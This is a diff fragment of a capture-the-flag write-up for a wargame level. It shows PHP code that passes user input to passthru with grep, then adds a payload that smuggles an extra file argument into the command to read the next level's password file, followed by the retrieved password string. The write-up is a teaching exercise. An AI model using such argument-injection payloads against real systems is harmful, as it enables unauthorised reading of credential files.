@@ -19,3 +19,16 @@ this function check if input match '/[;|&]/' this if yes the output is Input con
      else {
         passthru("grep -i $key dictionary.txt");
 # exploit
+will use this payload 
+
+    $ /etc/natas_webpass/natas11 #
+
+$ is for Variable Usage
+
+and input the payload 
+<img width="1597" height="778" alt="2" src="https://github.com/user-attachments/assets/65f4a194-e79b-464e-ae63-ba86dfcfab11" />
+
+VUMQDmuITOEHzhviLE5V0VG9cPMQkyxd
+
+get flag!
+
